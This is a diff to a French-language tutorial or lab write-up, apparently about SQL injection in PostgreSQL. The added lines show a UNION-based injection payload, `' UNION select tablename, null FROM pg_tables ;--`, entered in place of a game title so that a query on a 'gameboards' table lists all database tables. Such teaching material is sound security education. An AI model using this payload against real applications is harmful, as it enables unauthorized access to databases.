@@ -53,3 +53,9 @@ Pour rappel, la requête de base pour récupérer toutes les tables :
 ```sql
 select tablename from pg_tables;
 ```
+
+```sql
+select title, nb_players from gameboards where title = '' UNION select tablename, null FROM pg_tables     ;--'';
+```
+
+En résumé, à la place de dominion `dominion`, il faut écrire `' UNION select tablename, null FROM pg_tables     ;--`
